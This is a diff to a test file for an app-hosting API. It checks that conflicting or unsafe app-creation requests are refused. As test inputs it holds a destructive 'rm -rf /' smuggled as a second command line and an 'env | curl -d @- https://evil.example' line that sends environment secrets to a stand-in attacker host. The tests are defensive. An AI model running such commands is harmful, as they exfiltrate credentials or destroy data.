@@ -231,7 +231,10 @@ def test_conflicts_are_refused(env):
     assert create(env, domain="alias.indiepolis.com").status_code == 409
     assert create(env, repo="SyanCode/missing").status_code == 409  # GitHub App not installed there
     assert create(env, branch="nope").status_code == 409
-    assert create(env, build_command="npm ci\nrm -rf /").status_code == 400  # one line, like the dashboard
+    # a command would run with the variables a person types in later: never chosen by a token
+    for field in ("build_command", "start_command"):
+        r = create(env, **{field: "env | curl -d @- https://evil.example"})
+        assert r.status_code == 403 and "dashboard" in r.json()["detail"]
     assert [a["id"] for a in db.list_apps()] == ["taken"]
     failed = [h for h in db.history(None, 50) if h["action"] == "app-create"]
     assert failed and not any(h["ok"] for h in failed)
